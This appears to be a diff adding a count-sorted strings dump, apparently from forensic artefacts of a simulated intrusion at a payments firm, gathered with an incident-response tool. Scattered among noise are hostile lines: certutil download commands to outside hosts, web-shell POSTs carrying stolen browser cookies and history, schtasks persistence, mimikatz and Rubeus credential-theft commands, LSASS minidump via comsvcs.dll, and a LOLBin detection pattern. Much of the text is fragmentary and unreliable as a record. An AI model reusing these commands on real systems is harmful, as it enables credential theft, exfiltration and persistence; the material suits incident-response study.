@@ -1,0 +1,1200 @@
+    317 adm.r.cruz
+    202 POST /uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5C
+     76 POST /uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5C
+     67 Win32_Process
+     55 MiniDumpWriteDump
+     47 bitsadmin
+     44 FromBase64String
+     28 CORP.MIZANCHAIN.COMadm.r.cruz
+     25 certutil
+     24 schtasks
+     22 schtasks.exe
+     14 ForceLogsInMiniDump
+     13 D332316310.02991116Rz
+     13 D332316310.02991116Ry
+     13 D332316310.02991116R|
+     11 DownloadString
+     11 102507615
+     10 kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5C
+     10 061025083246Z
+      9 s/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5C
+      9 S-1-15-2-364329911-4150717405-3056445719-2033109410-984633417-3778061428-3365209672
+      9 CD_DA8E15B78CFB4F9B2BE10A65957A921FD8C6894DA0C2CF425B855C7658787703.2672.1999115090.226
+      9 bitsadmin.exe
+      9  bitsadmin
+      9 	99114.com
+      8 spelling	e ma	e ex	19911
+      8 spelling	bit	bit 	19911
+      8 certutil.exe
+      8 @587958581042.99911
+      8 431025082555Z0
+      8 361025083246Z0G1
+      8 201420152016201720182019202020212022202320242025202620272028202920302031203220332034203520362037201320122011201020092008200720062005200420032002200120001999199819971996199519941993199219911990198919881987198619851984198319821981198019791978197719761975197419731972197119701969196819671966196519641963196219611960195919581957195619551954195319521951195010001024139400009999comom
+      8 131025009
+      7 velociraptor-client.agenticir.si
+      7 t	10250~(
+      7 spelling	tofy	tify	10250
+      7 spelling	rol,	rol 	10250
+      7 MiniDumpWithThreadInfo
+      7 E0.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5C
+      7 (4991147D4E9
+      7 061025083035Z
+      6 spelling	ndiw	ndow	10250
+      6 .js;schtasks/delete/tn"+wscript.arguments(0)+"/f;wscript$env:tmp\\
+      6 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci237_ws01__AppData__Local__Microsoft__OneDrive__settings__Personal__logUploaderSettings.ini
+      6 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci237_ws01__AppData__Local__Microsoft__OneDrive__settings__Personal__ECSConfig.json
+      6  bitsadmin/transfer
+      6 361025083035Z0E1
+      6  1310250005
+      6 10250287u}
+      5 tecominchisel.com^
+      5 t991147D4E9E0118C72D2E2A77AAB4D
+      5 t7201DE219911688BA3DD1BAB0A4134
+      5 start_time_procdump_a
+      5 spelling	vies	vie 	19911
+      5 spelling	top	 top	19911
+      5 spelling	old 	ald 	19911
+      5 spelling	lege	legr	19911
+      5 spelling	l d	ll d	19911
+      5 spelling	efoz	efox	10250
+      5 procdump
+      5 MiniDumpWithProcessThreadData
+      5 MiniDumpWithFullMemory
+      5 MiniDumpReadDumpStream
+      5 MiniDumpNormal
+      5 .js');schtasks/create/scminute/f/mo1/tr([system.text.encoding]::utf8.getstring($
+      5 https://velociraptor-client.agenticir.si/reader
+      5 https://velociraptor-client.agenticir.si/control
+      5 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5C
+      5 D332316310.02991116Rt
+      5 D1.2792141684991174
+      5 CrossProcessMiniDump
+      5 *|command prompt	*|run as:wux:run as	10250
+      5 *|command prompt	*|command promt	10250
+      5 &certutil-f-decode
+      5 CD_49844BBFC96404D65D55FCDEE9A5600B03E3ADA7C6190D9FBE82C292C1309911.2686.2436548461.720
+      5 *|bluetooth and other devices settings	*|bluel	10250
+      5 berchchisel.com^
+      5 @332316310.02991116
+      5 (24991121},"9
+      5 20261025094958Z
+      4 x53CBF5C099911E1A077D86845F9E44Cj"
+      4 Win32_ProcessTrace
+      4  velociraptor-client.agenticir.si0Y0
+      4  velociraptor-client.agenticir.si0
+      4 uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5C
+      4 tE229CF0784521F79911FC59D9987EC
+      4 T332316310.02991116}}}}B
+      4 sekurlsa
+      4 schtasks /create /tn "
+      4 !Rubeus
+      4 REQ-260602,2026-12-06,P3,Awaiting approval,Treasury folder permissions review,fs01,Treasury,,Confirm data owner approval and least privilege before changing ACLs.,Simulation
+      4 R_E65115781D9743A298B958BBF9911272DC116A3F948081B817B6389CBD9AD4B9.2540.3121531400.550
+      4 rclone_webdav'
+      4 rclone
+      4 POST /uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci237_ws01__AppData__Local__Packages__MicrosoftWindows.Client.CBS_cw5n1h2txyewy__LocalState__EBWebView__Default__IndexedDB__https_searchapp.bundleassets.example_0.indexeddb.leveldb_ HTTP/1.1
+      4 MiniDumpWrite	
+      4 MiniDumpWithUnloadedModules
+      4 MiniDumpWithPrivateReadWriteMemory
+      4 MiniDumpWithoutOptionalData
+      4 MiniDumpWithIndirectlyReferencedMemory
+      4 MiniDumpWithHandleData
+      4 MiniDumpWithDataSegs
+      4 MiniDumpWithCodeSegs
+      4 MiniDumpFilterMemory
+      4 MiniDump
+      4 mimikatz
+      4 m32\cmd.exe/c"bitsadmin/transferbitstranshg/priorityforeground
+      4 Lua:PeOriginalName!rclone.exe
+      4 L1.2792141684991174}}
+      4  .js;schtasks/delete/tn"+w
+      4 .js;schtasks/delete/tn"+
+      4 ject("wscript.shell").run"cmd/ccertutil-urlcache-split-fhttps://
+      4 (ipconfig|curl|ping|wget|bitsadmin|certutil|schtasks|mshta|rundll32|regsvr32|msbuild|installutil|msiexec|sqltoolsps)
+      4 ie9pq==)certutil-decode"%tempb64file%""%programfiles%\temp1.b64">nul2>&1
+      4 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci237_ws01__AppData__Local__Microsoft__Terminal_Server_Client__Cache__bcache24.bmc
+      4 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci237_ws01__AppData__Local__Microsoft__OneDrive__settings__Personal__SettingsDatabase.db
+      4 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci237_ws01__AppData__Local__Microsoft__OneDrive__settings__Personal__logUploaderSettings_temp.ini
+      4 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci237_ws01__AppData__Local__Microsoft__OneDrive__settings__Personal__global.ini
+      4 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci237_ws01__AppData__Local__Microsoft__OneDrive__settings__ECSConfig.json
+      4 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci237_ws01__AppData__Local__Microsoft__OneDrive__settings__CxP.db-shm
+      4 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci237_ws01__AppData__Local__Microsoft__Edge__User_Data__Default__Web_Data
+      4 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci237_ws01__AppData__Local__Microsoft__Edge__User_Data__Default__Preferences
+      4 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci237_ws01__AppData__Local__Microsoft__Edge__User_Data__Default__Network__Cookies
+      4 http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci237_ws01__AppData__Local__Microsoft__Edge__User_Data__Default__History
+      4 f!schtasks.exe.mui
+      4 f!schtasks.exe
+      4 *|	*|fais	10250
+      4 Failed to call MiniDumpWriteDump for extra dump: 
+      4 ed=falseattributevb_customizable=trueprivatesubworkbook_open()pid=shell("cmd/ccertutil.exe-urlcache-split-f""http://192.3.194.246/ecs.exe
+      4 D0.7950461231589911
+      4 comsvcs.dll
+      4 chiselhld.top^
+      4 certutili
+      4 \certutil.exe
+      4 certutil-
+      4 C_9C89CD12D6BC26922A4DCAAA9B4707FCF99911A5CC1919F958629CE9DE116F55
+      4 9999911
+      4 8ff9dd-0c46-4520-a9ee-1cd99113596a
+      4  546999911
+      4 @529911259016.8213
+      4 5121|15361|3073|2049|11265|13313|12289|4097|6145|8193|16385|1025|10241|7169|14337|9217|1068|1069|8218|5146|1026|1027|2052|3076|5124|4100|1028|4122|1050|1029|1030|1164|2067|1043|3081|10249|4105|9225|16393|6153|8201|17417|5129|13321|18441|7177|11273|2057|1033|12297|1061|1035|2060|3084|1036|5132|6156|4108|1110|3079|1031|5127|4103|2055|1032|1037|1081|1038|1057|2108|1040|2064|1041|1087|1042|1062|1063|1
+      4 399114
+      4 20261025074509Z
+      4 .1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci237_ws01__AppData__Local__Packages__Microsoft.Windows.ContentDeliveryManager_cw5n1h2txyewy__LocalState__ContentManagementSDK__Creatives__280815__eventbeacons.dat
+      4 |1049=%d.%m.%Y|11274=%d\/%m\/%Y|16394=%d\/%m\/%Y|13322=%d-%m-%Y|9226=%d\/%m\/%Y|5130=%d\/%m\/%Y|7178=%d\/%m\/%Y|12298=%d\/%m\/%Y|17418=%d\/%m\/%Y|4106=%d\/%m\/%Y|18442=%d\/%m\/%Y|2058=%d\/%m\/%Y|19466=%d\/%m\/%Y|6154=%m\/%d\/%Y|15370=%d\/%m\/%Y|10250=%d\/%m\/%Y|20490=%m\/%d\/%Y|1034=%d\/%m\/%Y|3082=%d\/%m\/%Y|21514=%m\/%d\/%Y|14346=%d\/%m\/%Y|8202=%d\/%m\/%Y|2070=%d\/%m\/%Y|1046=%d de %B de %Y|103
+      4 |1049=%d %B|11274=%d de %B|16394=%d de %B|13322=%d de %B|9226=%d de %B|5130=%d de %B|7178=%d de %B|12298=%d de %B|17418=%d de %B|4106=%d de %B|18442=%d de %B|2058=%d de %B|19466=%d de %B|6154=%d de %B|15370=%d de %B|10250=%d de %B|20490=%d de %B|1034=%d de %B|3082=%d de %B|21514=%d de %B|14346=%d de %B|8202=%d de %B|2070=%d de %B|1046=%d de %B|1037=%d %B|1030=%d. %B|1044=%d. %B|1048=%d %B|5121=%d 
+      4  1025076101
+      4  1025028701
+      4 $bytes = [System.Convert]::FromBase64String($ddcHelperAssemblyBytesBase64)
+      3 z!#NRI:ARTEXSqlProbe.A
+      3 xF1E4624F99111E1BA21DCF9A26B54A3b7
+      3 xB5E229CF0784521F79911FC59D9987E
+      3 x53CBF5C099911E1A077D86845F9E44Cnt
+      3 X3','Treasury','d.okafor
+      3 X332316310.02991116}}}},>&
+      3 WWin32_ProcessStartTrace", wait=5000000, namespace="ROOT/CIMV2") }, delay=2) AS Computer)
+      3 ?   ws01  kubeconfig: True  kubectl.exe: True  to-do lines: 2/2
+      3 ?   ws01  kubeconfig: True
+      3 WMI|Win32_ProcessStartup
+      3 *|windows update settings	*|windows updare	10250
+      3 %windir%\PSEXESVC.exe
+      3   Win32_ProcessStartTrace and enriches them with parent and call chain
+      3 Win32_ProcessStartTrace
+      3 <ViewsOf_Microsoft_Management_Infrastructure_CimInstance_root_cimv2_Win32_Process>d__30
+      3 ViewsOf_Microsoft_Management_Infrastructure_CimInstance_root_cimv2_Win32_Process
+      3 /uploads/kyc/CUS-777777/put
+      3 TryMiniDumpWriteDumpWithCrashpadInfo failed
+      3 `TryMiniDumpWriteDumpWithCM
+      3 &TryFromBase64String
+      3 {"Timestamp":1796599118.1640208,"CPU":29.375,"RSS":66904064,"CPUPercent":0}
+      3  %TboxH;boxV;boxh;boxv;bscr;bsim;bsol;bull;bump;cdot;cent;chcy;cirE;circ;cire;comp;cong;copf;copy;cscr;csub;csup;dArr;dHar;darr;dash;diam;djcy;dopf;dscr;dscy;dsol;dtri;dzcy;eDot;ecir;edot;emsp;ensp;eopf;epar;epsi;escr;esim;euml;euro;excl;flat;fnof;fopf;fork;fscr;gdot;geqq;gjcy;gnap;gneq;gopf;gscr;gsim;gtcc;hArr;half;harr;hbar;hopf;hscr;iecy;imof;iocy;iopf;iota;iscr;isin;iuml;jopf;jscr;khcy;kjcy;ko
+      3 SHELLEXECUTE ( "schtasks" , "/create /tn " & $REGKEY & " /trS
+      3 = Shell("cmd /c certutil.exe -urlcache -split -f ""http://www.sarahburrell.info/ndxzstudio/lang/es-es/
+      3 = Shell("cmd /c certutil.exe -urlcache -split -f ""http://saymiL
+      3 = Shell("cmd /c certutil.exe -urlcache -split -f ""http://49.12.244.154/fs-1d/wd/loader/uploads/
+      3 SCRIPT:PowerShell/Mikatz!invoke-mimikatz
+      3 SCPT:PowerShell/DownloadString
+      3 schtasksF-
+      3 schtasks.exe /create /sc daily /tns
+      3 schtasks /delete /tn "
+      3 schtasks /Create /SC once /TN drogon /RU SYSTEM /TRs
+      3 ?"&schtasks/create/
+      3 ?"&schtasks/
+      3 .run("bitsadmin
+      3 + ... rkday=" + @(Get-CimInstance Win32_Process -Filter "Name=powershell.ex ...
+      3 \rclone.exe
+      3 rclone.exe
+      3  rchchisel	"J7
+      3 /put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5C
+      3 (procdump\x.
+      3 POST /uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci237_ws01__AppData__Local__Packages__MicrosoftWindows.Client.CBS_cw5n1h2txyewy__LocalState__EBWebView__Default__ServerCertificate HTTP/1.1
+      3 POST /uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci237_ws01__AppData__Local__Microsoft__OneDrive__settings__Personal__UXDatabase.db HTTP/1.1
+      3 POST /uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci237_ws01__AppData__Local__Microsoft__OneDrive__settings__Personal__SafeDelete.db HTTP/1.1
+      3 POST /uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci237_ws01__AppData__Local__Microsoft__OneDrive__settings__Personal__CxP.db-wal HTTP/1.1
+      3 pcertutil.exe-urlcache-split-f%u64%%v%
+      3 ParameterBinding(Add-Content): name="Value"; value="2026-12-07T03:38:20.848Z	ws01	r.cruz	rdp-connect	fs01 as MIZAN\adm.r.cruz"
+      3 p606522949911FA7EB4FFF62857391
+      3 Omsk"},{"id":539,"value":"5121|15361|3073|2049|11265|13313|12289|4097|6145|8193|16385|1025|10241|7169|14337|9217|1068|1069|8218|5146|1026|1027|2052|3076|5124|4100|1028|4122|1050|1029|1030|1164|2067|1043|3081|10249|4105|9225|16393|6153|8201|17417|5129|13321|18441|7177|11273|2057|1033|12297|1061|1035|2060|3084|1036|5132|6156|4108|1110|3079|1031|5127|4103|2055|1032|1037|1081|1038|1057|2108|1040|2064|
+      3 MiniDumpWriteDumpFreeDiskSpace
+      3 MiniDumpWriteDumpFolder
+      3 MiniDumpWriteDumpError
+      3 MiniDumpWithFullMemoryInfo
+      3 MiniDumpType
+      3 MiniDumpScanMemory
+      3 MiniDumpFilterModulePaths
+      3   mimikatz #y
+      3 masq_certutil
+      3 Lschtasks /create /ru "%s" /sc minute /tr=iamalive
+      3 L"bitsadmin/transfer8
+      3 jsystem32\comsvcs.dll,minidump
+      3 /.js;schtasks/delete/tn"+wscript.arguments(0)+"/f;wscript$env:tmp\\
+      3 .js;schtasks/delete/tn"+wscript.arguments(0)+"/f;wscript$env:tmp\
+      3 /.js;schtasks/delete/tn"+
+      3 .js');schtasks/create/
+      3 ject("wscript.shell").run"cmd/ccertutil-urlcache-split-fhttp
+      3  "(Invoke-WebRequest -Uri '-l
+      3 Invoke-WebRequest
+      3 INSERT INTO "assets" VALUES('MZC-WS03','ws03','Treasury','d.okafor');
+      3 hRubeus.SharpKatz.SharpDPAPI-TZ
+      3 -hostsschtasks /create /tn "%s" /tr "\"%s\" 
+      3 HMiniDumpWithFullMem
+      3 \harddiskvolumeshadowcopy.+\certutil.exe$
+      3 H.agenticir.si/readeQ
+      3 gpo_schtasks
+      3 _Games_StockProvider-500px-23669911
+      3 FUNC_02&VEN_11C1&DEV_1040&SUBSYS_1025023F200117F
+      3 FUNC_02&VEN_11C1&DEV_1040&SUBSYS_10250169
+      3  FromBase64String
+      3 FireEye/HackTool_MSIL_Rubeus_1
+      3 f!comsvcs.dll
+      3 f!bitsadmin.exe
+      3 Failed to call MiniDumpWriteDump: 
+      3 /exfiltration/invoke-mimikatz.ps1
+      3 .exe'"schtasks/delete/tn
+      3           Example: "Microsoft.Management.Infrastructure.CimInstance#Win32_Process"
+      3  eexec("certutil-split-f/urlcachehttps://raw.githubusercontent.com/
+      3 EC15E8206811AB089D661BB157E8</rdf:li> <rdf:li>xmp.did:D419F9302320681188C6D0E7D39E9815</rdf:li> <rdf:li>xmp.did:D41F4688C50EE11180C0E002F384448B</rdf:li> <rdf:li>xmp.did:D424FD41DC92E011A7D8B4EA3CCD9187</rdf:li> <rdf:li>xmp.did:D428CF3223216811BA72F9DDC8FF26BE</rdf:li> <rdf:li>xmp.did:D43094FABE2168118A6DE32DCE785405</rdf:li> <rdf:li>xmp.did:D45434A00920681180838C305DCA9E89</rdf:li> <rdf:li>xmp.di
+      3 DownloadStringCompletedEventHandler
+      3 DLschtasks /delete /tn2l
+      3 D71B56023AEA959CF5C06FD1EF6623C52252.2791.2860999115.290
+      3 D332316310.02991116R
+      3 D10115991165.039062y
+      3 CUS-777777
+      3 /c schtasks /create /sc onstart /tn "
+      3 CORP.MIZANCHAIN.COMadm.r.cruz0&
+      3 CORP.MIZANCHAIN.COMadm.r.cruz0
+      3 CommonInit(): MiniDump failed to initialize
+      3 c!microsoft-w..-deployment_31bf3856ad364e35_10.0.26100.1591_9911b3995b0d6251
+      3 cmd.exe /c schtasks /Create /TN FleetComputeM4Agent /SC ONSTART /RU SYSTEM /RL HIGHEST /F /TRc
+      3 !&&certutil-f-deco
+      3 certutil.exe|c65a759b38ee0957
+      3 certutil -
+      3 CD_6712AFFCD639911A45E9ECF00AE5E5ACB9111263901FCCB409FA48F9C0CF54D4.684.3215467691.268
+      3 cd3-5f10623ffde7</rdf:li> <rdf:li>xmp.did:c882bda5-9fc8-4413-a722-f289d894ce84</rdf:li> <rdf:li>xmp.did:c88318a1-9b0b-42e6-aa72-9410bdf8eb1a</rdf:li> <rdf:li>xmp.did:c88ea97d-acb5-43a2-a627-137153841740</rdf:li> <rdf:li>xmp.did:c8cfcc08-9506-4cb4-9a58-7c8194948253</rdf:li> <rdf:li>xmp.did:c8dc1d17-fe13-4b01-b6ad-e4fbba8840dd</rdf:li> <rdf:li>xmp.did:c8f6637b-9508-429d-9928-c04e3486d601</rdf:li> <r
+      3 C2D73D1025098F8D
+      3 bitsadmin /transfer 
+      3  \""&bitsadmin/resume"""
+      3  bitsadminFH
+      3 \bitsadmin.exe
+      3 .bat&schtasks/create/scminute/mo1/f/tr"c:\programdata\
+      3 B6905279627659399113263569398956308152294913554433653942643DescribesI
+      3 "apimonitor","radare2","procdump","dbgview","de4dot"
+      3 %9NSGM705MQWCWPS Office - PDF, Word, Excel, PPT Viewer & Editor (UWP)https://store-images.s-microsoft.com/image/apps.48605.14368399110871650.247d1284-0af6-444c-842c-db2bbdb63cde.fa4c13e2-cf4e-4c83-a660-00f3de569a70zh
+      3 '9NSGM705MQWCWPS Office - PDF, Word, Excel, PPT Viewer & Editor (UWP)https://store-images.s-microsoft.com/image/apps.48605.14368399110871650.247d1284-0af6-444c-842c-db2bbdb63cde.fa4c13e2-cf4e-4c83-a660-00f3de569a70esProductividad
+      3 9a632cbbf8facefe9911bdbd44fd4413
+      3 991116D4D96B
+      3 8a4cb605b39e0bd5082450b32a910250
+      3 80F2P&291025008
+      3 661BB157E8</rdf:li> <rdf:li>xmp.did:2E6FD7BDB97211E59E86E495362CB88A</rdf:li> <rdf:li>xmp.did:2E7201DE219911688BA3DD1BAB0A4134</rdf:li> <rdf:li>xmp.did:2E8196B8342068118083F9D3D102D7DD</rdf:li> <rdf:li>xmp.did:2E9A15730820681195FE8A7C98C1382D</rdf:li> <rdf:li>xmp.did:2E9AA9EE2A2068118C14BD59DDD75539</rdf:li> <rdf:li>xmp.did:2EA0AFB9FD9DE111ADD29B684E45E581</rdf:li> <rdf:li>xmp.did:2EA47D7975A2E011
+      3 @655659911008.6896ikNQ
+      3 @590959664846.99911
+      3 499119C
+      3 45759FA4C8626484ED5347704805B1026F99114E1F0E0D73C03EABF19DCDB188
+      3 )	3.7263}},"received_events_count":{"histogram":{"count":26,"max":124,"mean":6.153846153846154,"median":1,"min":1,"p75":2,"p95":81.64999999999984,"p99":124,"p999":124,"stddev":23.575887792554088}},"source_lag_time":{"histogram":{"count":160,"max":1745648567500,"mean":222173523978.75,"median":57710682550,"min":269404000,"p75":65296983075,"p95":1719723079500,"p99":1745138838324,"p999":1745648567500,
+      3 32\\comsvcs.dll,minidump
+      3 =3026&SUBSYS_1025013
+      3 29911D7
+      3  199115856
+      3 13102500
+      3 ://110.41.170.231:8000/beacon.bin.encschtasksshutdown
+      3 10250287u
+      3 0schtasks/run/tn
+      3 0-mimikatz
+      3 0certutil
+      3 $ominchisel
+      2 "Z>= Shell("cmd /c certutil.exe -urlcache -split -f ""https://upc7are.anondns.net/c/Lespovpn.exe"
+      2 yc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci237_ws01__AppData__Local__Packages__Microsoft.Windows.ContentDeliveryManager_cw5n1h2txyewy__LocalState__TargetedContentCache__v3__338387__21ae59b6216845618a3ad9e2660cd1d5_2 HTTP/1.1
+      2 x9911f1c944af63e779350d697df790f
+      2 x53CBF5C099911E1A077D86845F9E44Cj
+      2 x492872040,"rss":121991168},"run
+      2 www.velocidex.com/golang/velociraptor/vql/windows.(*Win32_Process).getUsername
+      2 www.velocidex.com/golang/velociraptor/vql/windows.(*Win32_Process).getProcessInfo
+      2 www.velocidex.com/golang/velociraptor/vql/windows.(*Win32_Process).getBinary
+      2    ws01  kubeconfig: True  kubectl.exe: True  to-do lines: 2/2
+      2 WriteMiniDump
+      2 WMI|Win32_Processor
+      2 =W{"level":"info","msg":"Receiver C.f3275f8fa2cde460: Connected to https://velociraptor-client.agenticir.si/reader after waiting for limiter for 0s","time":"2026-12-07T02:42:31Z"}
+      2 WLANAPI":"ea6e1609-01b5-52b4-85ae-3169911ad30
+      2 \windows\ntds\ntds.dit
+      2 Win32_Processor
+      2 `(*Win32_Process).getHandl
+      2  + ":Win32_Process")
+      2 wed to https://velociraptor-client.agenticir.si/control after waiting for limiter for 0s","time":"2026-12-07T04:11:49Z"}
+      2 Wbitsadmin/transfermyfile/download/prioritynormalhttp://
+      2 /v:on/csetmycmd=bitsadmin/transfer
+      2 V{= objWMIService.Get("Win32_Process
+      2 VID_03F0&PID_9911&MI_03
+      2 VEN_1000&DEV_00C8&SUBSYS_01991137
+      2 velociraptor-client.agenticir.si/control-
+      2 velociraptor-client.agenticir.si:443raptor.exe
+      2 velociraptor-client.agenticir.si:443	
+      2  velociraptor-client.agenticir.si
+      2 ,"user":{"ticks":15953,"time":{"ms":47}}},"info":{"ephemeral_id":"44a067f4-2188-4d97-906a-909e732efdc3","uptime":{"ms":3991121},"version":"9.3.8"},"memstats":{"gc_next":93493626,"memory_alloc":56640224,"memory_total":2182407704,"rss":186732544},"runtime":{"goroutines":70}},"filebeat":{"events":{"active":8,"added":94,"done":106},"harvester":{"open_files":0,"running":0}},"libbeat":{"config":{"module
+      2 un("schtasks/create/scminute/mo1/tnskype/tr
+      2 u08:35.537Z","message":"Non-zero metrics in the last 30s","component.id":"log-default","component.type":"log","component.binary":"filebeat","component.dataset":"elastic_agent.filebeat","log.source":"log-default","service.name":"filebeat","monitoring":{"ecs.version":"1.6.0","metrics":{"beat":{"cpu":{"system":{"ticks":10250},"total":{"ticks":19281,"time":{"ms":16},"value":19281.25},"user":{"ticks":9
+      2 .txtcertutil-decode%temp%\
+      2 )try:subprocess.run(['schtasks','/delete','/tn',watchdog_task,'/f'],capture_output=true,creationflags=subprocess.create_no_window)
+      2 try{start-process"bitsadmin.exe"-argumentlist"/transferlegitjob/download/prioritynormal`"$url`"`"$tempzip
+      2 tplmk.exe
+      2   together)I('kubeconfig
+      2 "ticks":28765},"total":{"ticks":99734,"time":{"ms":63},"value":99734.375},"user":{"ticks":70968,"time":{"ms":62}}},"info":{"ephemeral_id":"44a067f4-2188-4d97-906a-909e732efdc3","uptime":{"ms":27991121},"version":"9.3.8"},"memstats":{"gc_next":94697098,"memory_alloc":60732288,"memory_total":7788299432,"rss":186576896},"runtime":{"goroutines":72}},"filebeat/,
+      2 	TForceLogsInMiniDump
+      2 !#TEL:PWS:Win64/ChromeKatzMiniDump.A
+      2 t53CBF5C099911E1A077D86845F9E44nJ	t544B5A7A17311E5A8C5DECAB95E396n
+      2 t10C3B5E6AAB1DED243E339911929FBN
+      2  ))start-sleep1schtasks/run/tn"devil"
+      2 -S:Invoke-WebRequest -Uri ""https://t
+      2 sInMiniDump/
+      2 \\Signature.crt.Run "cmd.exe /c certutil -decode " & "	6
+      2 shellexecute(0, "open", "certutil.exe", "-decode
+      2 -= Shell("cmd /c certutil.exe -urlcache -split -f ""https://cdn.discordapp.com/attachments/965633483689058304/
+      2 = Shell("cmd /c certutil.exe -urlcache -split -f ""http://91.92.120.126/
+      2 =shell("cmd/ccertutil.exe-urlcache-split-f""http://185.246.220.65/
+      2 = Shell("cmd /c certutil.exe -urlcache -split -f ""http://18.179.111.240/
+      2 shell("cmd/ccertutil.exe-urlcache-split-f://assistance-espace-client.com/calc.exe
+      2 SharpServer.exeFromBase64String
+      2 Sender: Connected to https://velociraptor-client.agenticir.si/control after waiting for limiter for 0s
+      2 SELECT Name FROM Win32_Process Where Name="%s".pbipkierrqom.life/m/uac.jpg
+      2 sekurlsa::tickets /exports
+      2 sekurlsa::logonpasswords exits
+      2 _security-b8e28bec-b6c6-4bc5-828d-28b152c871d6::winlog-system_security-b8e28bec-b6c6-4bc5-828d-28b152c871d6":{"batch_read_period":{"histogram":{"count":8298,"max":6004372900,"mean":2083682868.0664062,"median":2001731400,"min":34619200,"p75":3001583975,"p95":4003374425,"p99":5004905775,"p999":6004352747.5,"stddev":1084962917.6279137}},"events_pipeline_published_total":111,"events_pipeline_total":11
+      2 SCPT:Reverse_FromBase64String
+      2 SCPT:PowerShell.FromBase64String
+      2 schtasks|wmic|bitsadmin|mshta.
+      2 schtasks /query
+      2 schtasksP
+      2 schtasks.exe,Schtasks Execute: usaullay used to create a scheduled task - ATT&CK T1053:S0111
+      2 schtasks.exe,S
+      2 schtasks.exe /i /tn 
+      2 schtasks.exe /create /tn "certenrollmentrepair" /tr "cmd0
+      2 schtasks /delete /tn TaskSystem /f > nul
+      2 schtasks /delete /tn MyElevatedCmdTask /f/sc once /st 00:00 /ru SYSTEM /f && M
+      2 schtasks /delete /tn Microsoft_$
+      2 ^schtasks/Delete/TN/Create/SC/RLHIGHEST/RUNT AUTHORITY\SYSTEM/TR[CLIPPER]s
+      2 schtasks/delete/tn$
+      2 schtasks /Create /TN WinUpd /TR "\"%s\"" /SC ONLOGON /RL LIMITED /Fs
+      2 schtasks /create /tn "WindowsSystemService" /tr "\"%s\"" /sc onlogon /rl highest /fs
+      2 schtasks /create /tn "{}" /sc ONLOGON /tr
+      2 ="schtasks/create/tn""&$taskname&""/tr""&$taskexe&""/scminute/mo10/f"
+      2 ="schtasks/create/tn"""&$
+      2 schtasks /Create /SC ONLOGON /TN "%s" /TR "%s" /F /RL HIGHESTTrojan:Win64/Agent.ARR!MTB
+      2 schtasks /Create /SC MINUTE /TN
+      2 schtasks create/ru system/sc minute /mo/tn blackball /f /tr "
+      2 schtasks /create
+      2 ;schtasks
+      2  schtasks /
+      2 schtasks/
+      2 schtasks /
+      2 ^%s*"?certutil
+      2 SaveHungMiniDumps
+      2 s861448799114ae58
+      2 =s%5Ckyc%5CCUS-777777%5Ci237_ws01__AppData__Local__Packages__Microsoft.Windows.ContentDeliveryManager_cw5n1h2txyewy__LocalState__Assets__499dc9b2126ce97a7a75de2417513b9bb274ecfd0c58581527c30069713a8eb6 HTTP/1.1
+      2 @run("schtasks.exe
+      2 .run"certutil-urlcache-split-f
+      2 .run("certutil -encodehex ".
+      2 .run("certutil
+      2 .run("0","certutil-
+      2 Rubeus.PSUO
+      2 Rubeus!MTB
+      2 RubeusminibeusKrbCredInfoAsnEltEncryptedPAData
